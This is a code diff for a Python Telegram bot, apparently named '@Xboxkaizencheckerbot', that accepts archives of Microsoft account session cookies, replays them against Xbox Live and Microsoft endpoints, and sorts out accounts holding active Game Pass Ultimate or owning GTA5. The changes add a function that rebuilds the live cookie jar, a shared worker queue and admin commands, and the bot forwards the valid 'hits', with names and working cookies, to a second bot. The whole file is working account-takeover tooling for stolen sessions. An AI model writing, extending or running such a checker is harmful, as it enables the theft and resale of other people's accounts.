@@ -1,6 +1,7 @@
 # =========================================================================
 # XBOX CHECKER BOT — @Xboxkaizencheckerbot
-# Engine: strict active Ultimate + GTA5 ownership via live collections endpoint.
+# Engine: strict active Ultimate + GTA5 ownership via collections v2.
+# Queue: 5 global workers, shared stack, per-job stop_event.
 # =========================================================================
 import os, sys, io, re, json, time, zipfile, tarfile, shutil, threading, traceback, tempfile, queue, random, string
 import concurrent.futures
@@ -54,7 +55,6 @@ RPS_URL = "https://user.auth.xboxlive.com/user/authenticate"
 XSTS_URL = "https://xsts.auth.xboxlive.com/xsts/authorize"
 PROFILE_URL = "https://profile.xboxlive.com/users/me/profile/settings"
 TITLEHUB_URL = "https://titlehub.xboxlive.com/users/xuid({xuid})/titles/titlehistory/decoration/Achievement,Image,Detail"
-# Collections is the one live GTA5 ownership oracle
 COLLECTIONS_URL = "https://collections.mp.microsoft.com/v6.0/collections/query"
 COMMERCE_RP = "https://licensing.xboxlive.com"
 PROFILE_LANDING_URL = "https://account.microsoft.com/?ref=MeControl&refd=account.microsoft.com"
@@ -230,6 +230,20 @@ def build_cookie_header_for_host(entries, url, force_account_cookies=False):
     for k,v in best.items():
         if k not in used and v: parts.append(f"{k}={v}")
     return "; ".join(parts)
+
+def rebuild_cookie_block(entries):
+    """Rebuild a Netscape-style cookie block from live session entries."""
+    seen, out = set(), []
+    for e in entries:
+        dom = (e.get("domain") or "login.live.com").lstrip(".")
+        name = e.get("name") or ""
+        val = e.get("value") or ""
+        if not name or not val: continue
+        key = (dom, name)
+        if key in seen: continue
+        seen.add(key)
+        out.append(f"{dom}\tTRUE\t{e.get('path','/')}\tFALSE\t0\t{name}\t{val}")
+    return "\n".join(out)
 
 def strip_prompt_login(url):
     if "login.microsoftonline.com" not in url.lower(): return url
@@ -458,7 +472,6 @@ def fetch_profile_titles(session, xsts_token, uhs, xuid):
 
 
 def _commerce_token(session, ms_tok):
-    """Mint XSTS token against licensing.xboxlive.com RP. Returns (token, uhs)."""
     if not ms_tok:
         return "", ""
     rps_ok = None
@@ -486,7 +499,6 @@ def _commerce_token(session, ms_tok):
 
 
 def _blob_has_gta5(blob):
-    """True if response blob mentions GTA5 title or product id."""
     low = (blob or "").lower()
     for pid in GTA5_PRODUCT_IDS_SET:
         if pid.lower() in low:
@@ -498,10 +510,6 @@ def _blob_has_gta5(blob):
 
 
 def check_gta5_ownership(session, ms_tok, xuid):
-    """
-    REAL ownership gate via the one live endpoint: collections/query v2.
-    Title history is NEVER counted. Dead endpoints dropped.
-    """
     if not xuid:
         return False, "no_xuid"
     if not ms_tok:
@@ -551,7 +559,7 @@ def check_gta5_ownership(session, ms_tok, xuid):
     return False, "collections_no_gta5"
 
 
-def check_cookie(label, entries, cookie_block):
+def check_cookie(label, entries, cookie_block, stop_event=None):
     session=requests.Session(); session.verify=False
     adapter=HTTPAdapter(pool_connections=20,pool_maxsize=20)
     session.mount("https://",adapter); session.mount("http://",adapter)
@@ -569,6 +577,9 @@ def check_cookie(label, entries, cookie_block):
                     k=f"{s['title']}|{s['expiry']}"
                     if k not in seen: seen.add(k); active_from_hops.append(s)
         tier_html=detect_tier_in_text(" ".join(a["title"] for a in active_from_hops)) if active_from_hops else ""
+
+        if stop_event is not None and stop_event.is_set():
+            return {"status":"expired","info":"cancelled"}
 
         tokens={}
         for name,scope in (("user_auth","service::user.auth.xboxlive.com::MBI_SSL"),("xbl","service::user.auth.xboxlive.com::MBI_SSL")):
@@ -596,10 +607,15 @@ def check_cookie(label, entries, cookie_block):
                     if gamertag and profile["gamertag"] in ("N/A","",None): profile["gamertag"]=gamertag
                     extras=[gamertag,xuid]
 
+        if stop_event is not None and stop_event.is_set():
+            return {"status":"expired","info":"cancelled"}
+
         xhr_active=[]; xhr_logs=[]
         amc_tok = next((e["value"] for e in entries if e["name"]=="AMCAccessToken"), "")
         raw_dump=""
         for url in SERVICES_API_CANDIDATES:
+            if stop_event is not None and stop_event.is_set():
+                return {"status":"expired","info":"cancelled"}
             h={"User-Agent":USER_AGENT,
                "Cookie":build_cookie_header_for_host(entries,url,force_account_cookies=True),
                "Accept":"application/json, text/plain, */*",
@@ -631,7 +647,9 @@ def check_cookie(label, entries, cookie_block):
         chosen=tier_html or tier_xhr
         if billing_failed: chosen=""
 
-        # HARDCORE: only Ultimate counts
+        # Rebuild live cookie block before returning — ship the live jar, not stale snippet.
+        live_block = rebuild_cookie_block(entries) or cookie_block
+
         if chosen and "ultimate" in chosen.lower():
             if profile is None:
                 profile={"gamertag":"UNVERIFIED","gamerscore":"0","gs_int":0,"account_tier":"","real_name":"","country":""}; titles=[]
@@ -643,7 +661,7 @@ def check_cookie(label, entries, cookie_block):
                   "real_name":profile["real_name"],"titles":titles,"total_titles":len(titles),"has_gamepass":True,"gp_type":chosen,
                   "verified_expiry":max(exp_dates) if exp_dates else "UNVERIFIED","verify_note":"live_paid_active",
                   "source":"services_api_subscriptions" if tier_xhr else "sso_hops",
-                  "has_gta5":gta5_owned,"gta5_note":gta5_note,"cookie_block":cookie_block}
+                  "has_gta5":gta5_owned,"gta5_note":gta5_note,"cookie_block":live_block}
             return {"status":"gta5_with_sub" if gta5_owned else "gamepass","data":data}
 
         dump_debug("no_live_active",label,
@@ -782,7 +800,7 @@ def prepare_job(uploaded_path, orig_name, job_dir):
     return True, all_bundles, f"{len(txts)} txt / {len(all_bundles)} bundles"
 
 # =========================================================================
-# ===== TELEGRAM — anti-flood, per-user queue, containers =================
+# ===== TELEGRAM — anti-flood, shared stack, global worker pool ===========
 # =========================================================================
 bot = telebot.TeleBot(BOT_TOKEN, parse_mode=None)
 hits_bot = telebot.TeleBot(HITS_BOT_TOKEN, parse_mode=None)
@@ -790,11 +808,15 @@ hits_bot = telebot.TeleBot(HITS_BOT_TOKEN, parse_mode=None)
 user_state = {}
 state_lock = threading.Lock()
 
+# Global job queue — 5 workers drain it
+job_queue = queue.Queue()
+STOP_SIGNAL = object()
+
 def now_ts():
     return time.time()
 
 def check_flood(user_id):
-    st = user_state.setdefault(user_id, {"msgs": [], "stack": [], "running": False})
+    st = user_state.setdefault(user_id, {"msgs": [], "stack": [], "running": False, "current": None})
     cutoff = now_ts() - FLOOD_WINDOW
     st["msgs"] = [t for t in st["msgs"] if t > cutoff]
     if len(st["msgs"]) >= FLOOD_MAX_MSGS:
@@ -813,140 +835,157 @@ def send_hits_text(text, filename=None):
     except Exception:
         pass
 
-def get_worker_slot(uid):
-    st = user_state.setdefault(uid, {"stack": [], "running": False, "containers": 0})
-    return st
-
-scan_semaphore = threading.Semaphore(CONTAINERS)
-
-def process_job(uid, job):
+def process_job(job):
+    uid = job["uid"]
     chat_id = job["chat_id"]
     orig_name = job["orig_name"]
     uploaded_path = job["uploaded_path"]
     job_dir = job["job_dir"]
+    stop_event = job["stop_event"]
+
+    with state_lock:
+        st = user_state.setdefault(uid, {"stack": [], "running": False, "current": None})
+        st["current"] = orig_name
 
     try:
         ok, bundles, reason = prepare_job(uploaded_path, orig_name, job_dir)
     except Exception as e:
         bot.send_message(chat_id, f"❌ {orig_name}: prepare failed — {type(e).__name__}")
+        cleanup_job(uid, job_dir)
         return
 
     if not ok:
         bot.send_message(chat_id, f"❌ {orig_name} rejected — {reason}")
+        cleanup_job(uid, job_dir)
         return
 
-    if check_flood(uid):
-        bot.send_message(chat_id, "🚦 Slow down — rate limited. Try again in a few seconds.")
-        return
+    bot.send_message(chat_id, f"✅ {orig_name}\n📦 {reason}\n🔄 scanning...")
 
-    with scan_semaphore:
-        bot.send_message(chat_id, f"✅ {orig_name}\n📦 {reason}\n🔄 scanning...")
+    hits_paths = {
+        "gta5_with_sub":      os.path.join(job_dir, "GTA5_WithUltimate_ACTIVE.txt"),
+        "gamepass_ultimate":  os.path.join(job_dir, "GamePass_Ultimate_ACTIVE.txt"),
+    }
+    expired_path = os.path.join(job_dir, "Expired_Ignored.txt")
 
-        hits_paths = {
-            "gta5_with_sub":      os.path.join(job_dir, "GTA5_WithUltimate_ACTIVE.txt"),
-            "gamepass_ultimate":  os.path.join(job_dir, "GamePass_Ultimate_ACTIVE.txt"),
-        }
-        expired_path = os.path.join(job_dir, "Expired_Ignored.txt")
+    stats = {"checked": 0, "gta5_with_sub": 0, "ultimate": 0, "expired": 0, "error": 0}
+    lock = threading.Lock()
+    file_lock = threading.Lock()
 
-        stats = {"checked": 0, "gta5_with_sub": 0, "ultimate": 0, "expired": 0, "error": 0}
-        lock = threading.Lock()
-        file_lock = threading.Lock()
+    def append(path, text):
+        with file_lock:
+            try:
+                with open(path, "a", encoding="utf-8") as f:
+                    f.write(text + "\n")
+            except Exception:
+                pass
 
-        def append(path, text):
-            with file_lock:
-                try:
-                    with open(path, "a", encoding="utf-8") as f:
-                        f.write(text + "\n")
-                except Exception:
-                    pass
+    def worker(bundle):
+        if stop_event.is_set():
+            return
+        label, entries, block = bundle
+        res = check_cookie(label, entries, block, stop_event=stop_event)
+        st = res.get("status", "error")
+        with lock:
+            stats["checked"] += 1
+            data = res.get("data", {})
+            if st == "gamepass":
+                stats["ultimate"] += 1
+                append(hits_paths["gamepass_ultimate"], build_report(data, "gamepass_ultimate_active", label))
+            elif st == "gta5_with_sub":
+                stats["gta5_with_sub"] += 1
+                append(hits_paths["gta5_with_sub"], build_report(data, "gta5_with_ultimate_active", label))
+            elif st == "expired":
+                stats["expired"] += 1
+                append(expired_path, f"{label} | {res.get('info','')}")
+            else:
+                stats["error"] += 1
 
-        def worker(bundle):
-            label, entries, block = bundle
-            res = check_cookie(label, entries, block)
-            st = res.get("status", "error")
-            with lock:
-                stats["checked"] += 1
-                data = res.get("data", {})
-                if st == "gamepass":
-                    stats["ultimate"] += 1
-                    append(hits_paths["gamepass_ultimate"], build_report(data, "gamepass_ultimate_active", label))
-                elif st == "gta5_with_sub":
-                    stats["gta5_with_sub"] += 1
-                    append(hits_paths["gta5_with_sub"], build_report(data, "gta5_with_ultimate_active", label))
-                elif st == "expired":
-                    stats["expired"] += 1
-                    append(expired_path, f"{label} | {res.get('info','')}")
-                else:
-                    stats["error"] += 1
+    t0 = time.time()
+    try:
+        with concurrent.futures.ThreadPoolExecutor(max_workers=THREADS_PER_SCAN) as ex:
+            list(ex.map(worker, bundles))
+    except Exception:
+        traceback.print_exc()
+    elapsed = time.time() - t0
 
-        t0 = time.time()
-        try:
-            with concurrent.futures.ThreadPoolExecutor(max_workers=THREADS_PER_SCAN) as ex:
-                list(ex.map(worker, bundles))
-        except Exception:
-            traceback.print_exc()
-        elapsed = time.time() - t0
+    summary = (
+        f"🏁 {orig_name}\n"
+        f"⏱ {elapsed:.1f}s | ✅ {stats['checked']} checked\n"
+        f"Ultimate: {stats['ultimate']}\n"
+        f"GTA5+Ult: {stats['gta5_with_sub']}\n"
+        f"Expired/Ignored: {stats['expired']} | Err: {stats['error']}"
+    )
+    try:
+        bot.send_message(chat_id, summary)
+    except Exception:
+        pass
 
-        summary = (
-            f"🏁 {orig_name}\n"
-            f"⏱ {elapsed:.1f}s | ✅ {stats['checked']} checked\n"
-            f"Ultimate: {stats['ultimate']}\n"
-            f"GTA5+Ult: {stats['gta5_with_sub']}\n"
-            f"Expired/Ignored: {stats['expired']} | Err: {stats['error']}"
-        )
-        try:
-            bot.send_message(chat_id, summary)
-        except Exception:
-            pass
+    forward_map = [
+        ("GTA5_WithUltimate_ACTIVE.txt", hits_paths["gta5_with_sub"]),
+        ("GamePass_Ultimate_ACTIVE.txt", hits_paths["gamepass_ultimate"]),
+    ]
+    for nice_name, fpath in forward_map:
+        if os.path.isfile(fpath) and os.path.getsize(fpath) > 0:
+            try:
+                with open(fpath, "r", encoding="utf-8", errors="ignore") as f:
+                    content = f.read()
+                send_hits_text(content, filename=nice_name)
+            except Exception:
+                pass
 
-        # ---- forward HITS only (never expired) to second bot ----
-        forward_map = [
-            ("GTA5_WithUltimate_ACTIVE.txt", hits_paths["gta5_with_sub"]),
-            ("GamePass_Ultimate_ACTIVE.txt", hits_paths["gamepass_ultimate"]),
-        ]
-        for nice_name, fpath in forward_map:
-            if os.path.isfile(fpath) and os.path.getsize(fpath) > 0:
-                try:
-                    with open(fpath, "r", encoding="utf-8", errors="ignore") as f:
-                        content = f.read()
-                    send_hits_text(content, filename=nice_name)
-                except Exception:
-                    pass
+    cleanup_job(uid, job_dir)
 
+def cleanup_job(uid, job_dir):
     try:
         shutil.rmtree(job_dir, ignore_errors=True)
     except Exception:
         pass
+    with state_lock:
+        st = user_state.get(uid)
+        if st:
+            st["current"] = None
+            st["running"] = len(st.get("stack", [])) > 0
+
+def global_worker(worker_id):
+    while True:
+        job = job_queue.get()
+        if job is STOP_SIGNAL:
+            job_queue.task_done()
+            return
+        try:
+            process_job(job)
+        except Exception:
+            traceback.print_exc()
+        finally:
+            job_queue.task_done()
+
+def start_workers():
+    for i in range(CONTAINERS):
+        t = threading.Thread(target=global_worker, args=(i,), daemon=True)
+        t.start()
+    print(f"[workers] started {CONTAINERS} global workers")
 
 def add_to_stack(uid, job):
-    st = user_state.setdefault(uid, {"stack": [], "running": False})
-    if len(st["stack"]) >= MAX_STACK:
-        return False, len(st["stack"])
-    st["stack"].append(job)
-    return True, len(st["stack"])
+    with state_lock:
+        st = user_state.setdefault(uid, {"msgs": [], "stack": [], "running": False, "current": None})
+        if len(st["stack"]) >= MAX_STACK:
+            return False, len(st["stack"])
+        st["stack"].append(job)
+        st["running"] = True
+        return True, len(st["stack"])
 
 def kick_runner(uid):
-    st = user_state.setdefault(uid, {"stack": [], "running": False})
-    with state_lock:
-        if st.get("running"):
-            return
-        st["running"] = True
-
-    def _loop():
-        while True:
-            with state_lock:
-                st = user_state.get(uid)
-                if not st or not st["stack"]:
-                    st["running"] = False
-                    return
-                job = st["stack"].pop(0)
-            try:
-                process_job(uid, job)
-            except Exception:
-                traceback.print_exc()
-
-    t = threading.Thread(target=_loop, daemon=True)
-    t.start()
+    """Move user's stack into the global job queue."""
+    while True:
+        job = None
+        with state_lock:
+            st = user_state.get(uid)
+            if not st or not st["stack"]:
+                if st: st["running"] = False
+                break
+            job = st["stack"].pop(0)
+        if job:
+            job_queue.put(job)
 
 # =========================================================================
 # ===== BOT HANDLERS ======================================================
@@ -981,6 +1020,7 @@ def _save_uploaded(message):
     job = {
         "uid": uid, "chat_id": chat_id, "orig_name": orig_name,
         "uploaded_path": uploaded_path, "job_dir": job_dir,
+        "stop_event": threading.Event(),
     }
     ok, pos = add_to_stack(uid, job)
     if not ok:
@@ -998,24 +1038,141 @@ def on_document(message):
 @bot.message_handler(commands=['start', 'help'])
 def on_start(message):
     bot.reply_to(message,
-        "XBOX CHECKER\n"
-        "Send .zip / .rar / .7z / .txt with MS cookie bundles.\n"
-        "Auto-queue, auto-scan, hits forwarded. Expired never forwarded.\n"
-        "Hits: ACTIVE Ultimate + ACTIVE Ultimate with GTA5 ownership.\n"
-        f"Stack limit: {MAX_STACK} | Containers: {CONTAINERS} | Threads/scan: {THREADS_PER_SCAN}")
+        "🎀✨ XBOX CHECKER — BENCH IS LIT ✨🎀\n"
+        "\n"
+        "📦 Send .zip / .rar / .7z / .txt with MS cookie bundles.\n"
+        "🤖 Auto-queue · auto-scan · hits forwarded.\n"
+        "🔒 Hits: ACTIVE Ultimate + ACTIVE Ultimate with GTA5 ownership.\n"
+        "🚫 Expired never forwarded.\n"
+        "\n"
+        "🧸 Commands:\n"
+        "  🐱 /status — your stack + running flag\n"
+        "  🐾 /queue  — queued filenames\n"
+        "  ✂️ /cancel — stop your running job\n"
+        "  🆔 /id     — your Telegram ID\n"
+        "  💗 /health — admin: workers, users, tmp size\n"
+        "  🧺 /users  — admin: per-user stack sizes\n"
+        "  🧹 /cleanup — admin: purge stale tmp dirs\n"
+        "  📄 /dump   — admin: first expired debug capture\n"
+        "  🎀 /ping   — admin: pong\n"
+        "\n"
+        f"🎚 Stack limit: {MAX_STACK} | 🧵 Workers: {CONTAINERS} | ⚡ Threads/scan: {THREADS_PER_SCAN}")
+
+@bot.message_handler(commands=['status'])
+def on_status(message):
+    uid = message.from_user.id
+    st = user_state.get(uid, {})
+    stack = len(st.get("stack", []))
+    running = st.get("running", False)
+    current = st.get("current")
+    bot.reply_to(message, f"🐱 status\nstack: {stack}\nrunning: {running}\ncurrent: {current or '—'}")
+
+@bot.message_handler(commands=['queue'])
+def on_queue(message):
+    uid = message.from_user.id
+    st = user_state.get(uid, {})
+    names = [j.get("orig_name", "?") for j in st.get("stack", [])]
+    if not names:
+        bot.reply_to(message, "🐾 queue empty.")
+        return
+    body = "\n".join(f"  • {n}" for n in names[:30])
+    more = f"\n… +{len(names)-30} more" if len(names) > 30 else ""
+    bot.reply_to(message, f"🐾 queue ({len(names)}):\n{body}{more}")
+
+@bot.message_handler(commands=['cancel'])
+def on_cancel(message):
+    uid = message.from_user.id
+    with state_lock:
+        st = user_state.get(uid)
+        if not st:
+            bot.reply_to(message, "✂️ nothing to cancel.")
+            return
+        cancelled = 0
+        for j in st.get("stack", []):
+            j["stop_event"].set()
+            cancelled += 1
+        st["stack"].clear()
+        cur = st.get("current")
+    bot.reply_to(message, f"✂️ cancelled {cancelled} queued jobs" + (f" + current: {cur}" if cur else ""))
+
+@bot.message_handler(commands=['id'])
+def on_id(message):
+    bot.reply_to(message, f"🆔 {message.from_user.id}")
+
+@bot.message_handler(commands=['ping'])
+def on_ping(message):
+    if message.from_user.id != ADMIN_ID:
+        bot.reply_to(message, "🛸 pong")
+        return
+    bot.reply_to(message, "pong 🟢")
+
+@bot.message_handler(commands=['health'])
+def on_health(message):
+    if message.from_user.id != ADMIN_ID:
+        bot.reply_to(message, "🔒 admin only.")
+        return
+    qsize = job_queue.qsize()
+    total_users = len(user_state)
+    try:
+        du = sum(os.path.getsize(os.path.join(dp, f))
+                 for dp, _, fns in os.walk(TMP_ROOT) for f in fns)
+    except Exception:
+        du = 0
+    bot.reply_to(message, f"💗 health\nworkers: {CONTAINERS}\nqueue: {qsize}\nusers: {total_users}\ntmp: {du//1024} KB")
+
+@bot.message_handler(commands=['users'])
+def on_users(message):
+    if message.from_user.id != ADMIN_ID:
+        bot.reply_to(message, "🔒 admin only.")
+        return
+    if not user_state:
+        bot.reply_to(message, "🧺 no users yet.")
+        return
+    lines = []
+    for uid, st in list(user_state.items())[:50]:
+        lines.append(f"  {uid}: stack={len(st.get('stack', []))} running={st.get('running', False)}")
+    bot.reply_to(message, "🧺 users:\n" + "\n".join(lines))
+
+@bot.message_handler(commands=['cleanup'])
+def on_cleanup(message):
+    if message.from_user.id != ADMIN_ID:
+        bot.reply_to(message, "🔒 admin only.")
+        return
+    removed = 0
+    try:
+        for name in os.listdir(TMP_ROOT):
+            p = os.path.join(TMP_ROOT, name)
+            if name.startswith("job_") and os.path.isdir(p):
+                shutil.rmtree(p, ignore_errors=True)
+                removed += 1
+    except Exception:
+        pass
+    bot.reply_to(message, f"🧹 cleaned {removed} dirs")
+
+@bot.message_handler(commands=['dump'])
+def on_dump(message):
+    if message.from_user.id != ADMIN_ID:
+        bot.reply_to(message, "🔒 admin only.")
+        return
+    if not os.path.isfile(DEBUG_DUMP):
+        bot.reply_to(message, "📄 no debug dump yet.")
+        return
+    try:
+        with open(DEBUG_DUMP, "rb") as f:
+            bot.send_document(message.chat.id, f, caption="📄 debug_first_expired")
+    except Exception as e:
+        bot.reply_to(message, f"📄 dump failed: {type(e).__name__}")
 
 @bot.message_handler(func=lambda m: True)
 def on_text(message):
-    if message.from_user.id == ADMIN_ID and message.text and message.text.strip() == "/ping":
-        bot.reply_to(message, "pong 🟢")
-        return
-    bot.reply_to(message, "Send a file (.zip / .rar / .7z / .txt) to queue a scan.")
+    bot.reply_to(message, "Send a file (.zip / .rar / .7z / .txt) to queue a scan. /start for commands.")
 
 # =========================================================================
 # ===== START =============================================================
 # =========================================================================
 def main():
     print("Xbox checker bot starting...")
+    start_workers()
     try:
         me = bot.get_me()
         print(f"checker bot: @{me.username}")
